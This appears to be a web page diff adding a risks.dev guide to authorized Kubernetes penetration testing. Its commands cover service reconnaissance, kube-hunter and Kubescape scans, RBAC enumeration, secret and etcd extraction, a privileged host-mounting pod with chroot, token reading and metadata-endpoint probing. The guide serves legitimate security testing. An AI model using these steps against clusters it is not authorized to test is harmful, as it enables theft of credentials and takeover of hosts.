@@ -1,0 +1,331 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Kubernetes Penetration Testing | risks.dev</title>
+<meta name="description" content="Evaluates Kubernetes cluster security by actively simulating attacker techniques against the API server, kubelet, etcd, pods, RBAC, network policy, and...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-kubernetes-penetration-testing">
+<meta property="og:title" content="Performing Kubernetes Penetration Testing | risks.dev">
+<meta property="og:description" content="Evaluates Kubernetes cluster security by actively simulating attacker techniques against the API server, kubelet, etcd, pods, RBAC, network policy, and...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-kubernetes-penetration-testing">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/container-security">Container security</a></nav>
+<h1>Performing Kubernetes Penetration Testing</h1>
+<p class="lead">Evaluates Kubernetes cluster security by actively simulating attacker techniques against the API server, kubelet, etcd, pods, RBAC, network policy, and secrets, using kube-hunter, Kubescape, peirates, and manual kubectl exploitation to find paths to cluster compromise. Use for an authorized penetration test or hands-on validation that controls actually stop an attacker. Keywords: kube-hunter, Kubescape, peirates, kubelet 10250, anonymous auth, token theft, lateral movement, cluster takeover. Do not use for a configuration-only compliance audit - use performing-kubernetes-cis-benchmark-with-kube-bench.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-core-concepts">Core Concepts</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-validation-commands">Validation Commands</a></li><li><a href="#s-references">References</a></li></ul></details>
+<blockquote>
+<p><strong>Note from risks.dev:</strong> We changed this guide on December 19, 2026: installs now use fixed versions and check downloads before running them; corrected tool options that don&#39;t exist in current versions.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>Kubernetes penetration testing systematically evaluates cluster security by simulating attacker techniques against the API server, kubelet, etcd, pods, RBAC, network policies, and secrets. Using tools like kube-hunter, Kubescape, peirates, and manual kubectl exploitation, testers identify misconfigurations that could lead to cluster compromise.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When conducting security assessments that involve performing kubernetes penetration testing</li>
+<li>When following incident response procedures for related security events</li>
+<li>When performing scheduled security testing or auditing activities</li>
+<li>When validating security controls through hands-on testing</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Authorized penetration testing engagement</li>
+<li>Kubernetes cluster access (various levels for different test scenarios)</li>
+<li>kube-hunter, kubescape, kube-bench installed</li>
+<li>kubectl configured</li>
+<li>Network access to cluster components</li>
+</ul>
+<h2 id="s-core-concepts">Core Concepts</h2>
+<h3 id="s-kubernetes-attack-surface">Kubernetes Attack Surface</h3>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Component</th>
+<th>Port</th>
+<th>Attack Vectors</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>API Server</td>
+<td>6443</td>
+<td>Auth bypass, RBAC abuse, anonymous access</td>
+</tr>
+<tr>
+<td>Kubelet</td>
+<td>10250/10255</td>
+<td>Unauthenticated access, command execution</td>
+</tr>
+<tr>
+<td>etcd</td>
+<td>2379/2380</td>
+<td>Unauthenticated read, secret extraction</td>
+</tr>
+<tr>
+<td>Dashboard</td>
+<td>8443</td>
+<td>Default credentials, token theft</td>
+</tr>
+<tr>
+<td>NodePort Services</td>
+<td>30000-32767</td>
+<td>Service exposure, application exploits</td>
+</tr>
+<tr>
+<td>CoreDNS</td>
+<td>53</td>
+<td>DNS spoofing, zone transfer</td>
+</tr>
+</tbody></table></div>
+<h3 id="s-mitre-att-ck-for-kubernetes">MITRE ATT&amp;CK for Kubernetes</h3>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Phase</th>
+<th>Techniques</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Initial Access</td>
+<td>Exposed Dashboard, Kubeconfig theft, Application exploit</td>
+</tr>
+<tr>
+<td>Execution</td>
+<td>exec into container, CronJob, deploy privileged pod</td>
+</tr>
+<tr>
+<td>Persistence</td>
+<td>Backdoor container, mutating webhook, static pod</td>
+</tr>
+<tr>
+<td>Privilege Escalation</td>
+<td>Privileged container, node access, RBAC abuse</td>
+</tr>
+<tr>
+<td>Defense Evasion</td>
+<td>Pod name mimicry, namespace hiding, log deletion</td>
+</tr>
+<tr>
+<td>Credential Access</td>
+<td>Secret extraction, service account token theft</td>
+</tr>
+<tr>
+<td>Lateral Movement</td>
+<td>Container escape, cluster internal services</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-external-reconnaissance">Step 1: External Reconnaissance</h3>
+<pre tabindex="0"><code># Discover Kubernetes services
+nmap -sV -p 443,6443,8443,2379,10250,10255,30000-32767 target-cluster.com
+
+# Check for exposed API server
+curl -k https://target-cluster.com:6443/api
+curl -k https://target-cluster.com:6443/version
+
+# Check anonymous authentication
+curl -k https://target-cluster.com:6443/api/v1/namespaces
+
+# Check for exposed kubelet
+curl -k https://node-ip:10250/pods
+curl http://node-ip:10255/pods  # Read-only kubelet</code></pre>
+<h3 id="s-step-2-automated-scanning-with-kube-hunter">Step 2: Automated Scanning with kube-hunter</h3>
+<pre tabindex="0"><code># Install kube-hunter
+pip install kube-hunter
+
+# Remote scan
+kube-hunter --remote target-cluster.com
+
+# Internal network scan (from within cluster)
+kube-hunter --interface
+
+# Pod scan (from within a pod)
+kube-hunter --pod
+
+# Generate report
+kube-hunter --remote target-cluster.com --report json --log output.json</code></pre>
+<h3 id="s-step-3-cis-benchmark-assessment-with-kube-bench">Step 3: CIS Benchmark Assessment with kube-bench</h3>
+<pre tabindex="0"><code># Run kube-bench on master node
+kube-bench run --targets master
+
+# Run on worker node
+kube-bench run --targets node
+
+# Check specific sections
+kube-bench run --targets master --check 1.2.1,1.2.2,1.2.3
+
+# JSON output
+kube-bench run --json &gt; kube-bench-results.json
+
+# Run as Kubernetes job
+# Read the job file first: it asks for access to the host
+curl -fsSLO https://raw.githubusercontent.com/aquasecurity/kube-bench/v0.17.0/job.yaml
+less job.yaml
+kubectl apply -f job.yaml
+kubectl logs -l app=kube-bench</code></pre>
+<h3 id="s-step-4-framework-compliance-with-kubescape">Step 4: Framework Compliance with Kubescape</h3>
+<pre tabindex="0"><code># Install kubescape
+# Download a fixed release, and only install it if the SHA-256 matches
+# To use a newer release, change the version and the SHA-256 together, using the maker's release page.
+curl -fsSLO https://github.com/kubescape/kubescape/releases/download/v4.0.23/kubescape_4.0.23_linux_amd64.deb
+echo &quot;eb63307b6900678b100655c9decb18b22d2b50fc9add40a412b552734c308987  kubescape_4.0.23_linux_amd64.deb&quot; | sha256sum -c - &amp;&amp; \
+  sudo apt-get install -y ./kubescape_4.0.23_linux_amd64.deb
+
+# Scan against NSA/CISA hardening guide
+kubescape scan framework nsa
+
+# Scan against MITRE ATT&amp;CK
+kubescape scan framework mitre
+
+# Scan against CIS Kubernetes Benchmark
+kubescape scan framework cis-v1.23-t1.0.1
+
+# Scan specific namespace
+kubescape scan framework nsa --namespace production
+
+# JSON output
+kubescape scan framework nsa --format json --output kubescape-report.json</code></pre>
+<h3 id="s-step-5-rbac-exploitation-testing">Step 5: RBAC Exploitation Testing</h3>
+<pre tabindex="0"><code># Check current permissions
+kubectl auth can-i --list
+
+# Check specific high-value permissions
+kubectl auth can-i create pods
+kubectl auth can-i create pods --subresource=exec
+kubectl auth can-i get secrets
+kubectl auth can-i create clusterrolebindings
+kubectl auth can-i '*' '*'  # cluster-admin check
+
+# Enumerate service account tokens
+kubectl get serviceaccounts -A
+kubectl get secrets -A -o json | jq '.items[] | select(.type==&quot;kubernetes.io/service-account-token&quot;) | {name: .metadata.name, namespace: .metadata.namespace}'
+
+# Check for overly permissive roles
+kubectl get clusterrolebindings -o json | jq '.items[] | select(.subjects[]?.name==&quot;system:anonymous&quot; or .subjects[]?.name==&quot;system:unauthenticated&quot;)'
+
+# Test service account impersonation
+kubectl --as=system:serviceaccount:default:default get pods</code></pre>
+<h3 id="s-step-6-secret-extraction-testing">Step 6: Secret Extraction Testing</h3>
+<pre tabindex="0"><code># List all secrets
+kubectl get secrets -A
+
+# Extract specific secret
+kubectl get secret db-credentials -o jsonpath='{.data.password}' | base64 -d
+
+# Check for secrets in environment variables
+kubectl get pods -A -o json | jq '.items[].spec.containers[].env[]? | select(.valueFrom.secretKeyRef)'
+
+# Check for secrets in mounted volumes
+kubectl get pods -A -o json | jq '.items[].spec.volumes[]? | select(.secret)'
+
+# Search etcd directly (if accessible)
+ETCDCTL_API=3 etcdctl --endpoints=https://etcd-ip:2379 \
+  --cacert=/etc/kubernetes/pki/etcd/ca.crt \
+  --cert=/etc/kubernetes/pki/etcd/server.crt \
+  --key=/etc/kubernetes/pki/etcd/server.key \
+  get /registry/secrets --prefix --keys-only</code></pre>
+<h3 id="s-step-7-pod-exploitation">Step 7: Pod Exploitation</h3>
+<pre tabindex="0"><code># Deploy test pod with elevated privileges
+cat &lt;&lt;EOF | kubectl apply -f -
+apiVersion: v1
+kind: Pod
+metadata:
+  name: pentest-pod
+  namespace: default
+spec:
+  hostNetwork: true
+  hostPID: true
+  containers:
+  - name: pentest
+    image: ubuntu:22.04
+    command: [&quot;sleep&quot;, &quot;infinity&quot;]
+    securityContext:
+      privileged: true
+    volumeMounts:
+    - name: host-root
+      mountPath: /host
+  volumes:
+  - name: host-root
+    hostPath:
+      path: /
+EOF
+
+# Exec into pod
+kubectl exec -it pentest-pod -- bash
+
+# From inside privileged pod - access host filesystem
+chroot /host
+
+# From inside any pod - check internal services
+curl -k https://kubernetes.default.svc/api/v1/namespaces
+cat /var/run/secrets/kubernetes.io/serviceaccount/token</code></pre>
+<h3 id="s-step-8-network-policy-testing">Step 8: Network Policy Testing</h3>
+<pre tabindex="0"><code># Check for network policies
+kubectl get networkpolicies -A
+
+# Test pod-to-pod communication (should be blocked by policies)
+kubectl run test-netpol --image=busybox --restart=Never -- wget -qO- --timeout=2 http://target-service.namespace.svc
+
+# Test egress to external services
+kubectl run test-egress --image=busybox --restart=Never -- wget -qO- --timeout=2 http://example.com
+
+# Test access to metadata service (cloud environments)
+kubectl run test-metadata --image=busybox --restart=Never -- wget -qO- --timeout=2 http://169.254.169.254/latest/meta-data/</code></pre>
+<h2 id="s-validation-commands">Validation Commands</h2>
+<pre tabindex="0"><code># Verify kube-hunter findings
+kube-hunter --remote $CLUSTER_IP --report json
+
+# Cross-validate with Kubescape
+kubescape scan framework nsa --format json
+
+# Check remediation effectiveness
+kube-bench run --targets master,node --json
+
+# Clean up pentest resources
+kubectl delete pod pentest-pod
+kubectl delete pod test-netpol test-egress test-metadata</code></pre>
+<h2 id="s-references">References</h2>
+<ul>
+<li><a href="https://github.com/aquasecurity/kube-hunter" rel="nofollow noopener">kube-hunter - Kubernetes Penetration Testing</a></li>
+<li><a href="https://github.com/kubescape/kubescape" rel="nofollow noopener">Kubescape - Kubernetes Security Platform</a></li>
+<li><a href="https://github.com/aquasecurity/kube-bench" rel="nofollow noopener">kube-bench - CIS Benchmark</a></li>
+<li><a href="https://attack.mitre.org/matrices/enterprise/containers/" rel="nofollow noopener">MITRE ATT&amp;CK Containers Matrix</a></li>
+<li><a href="https://microsoft.github.io/Threat-Matrix-for-Kubernetes/" rel="nofollow noopener">Kubernetes Threat Matrix - Microsoft</a></li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/container-security">Container security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-kubernetes-penetration-testing</code></li>
+<li>MITRE ATT&amp;CK: T1610, T1611, T1609, T1525</li>
+<li>NIST CSF: PR.PS-01, PR.IR-01, ID.AM-08, DE.CM-01</li>
+<li><a href="/skills/performing-kubernetes-penetration-testing/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-container-escape-attempts">Detecting Container Escape Attempts</a></li><li><a href="/wiki/guides/implementing-kubernetes-pod-security-standards">Implementing Kubernetes Pod Security Standards</a></li><li><a href="/wiki/guides/implementing-network-policies-for-kubernetes">Implementing Network Policies for Kubernetes</a></li><li><a href="/wiki/guides/securing-container-registry-with-harbor">Securing Container Registry with Harbor</a></li><li><a href="/wiki/guides/hardening-docker-containers-for-production">Hardening Docker Containers for Production</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
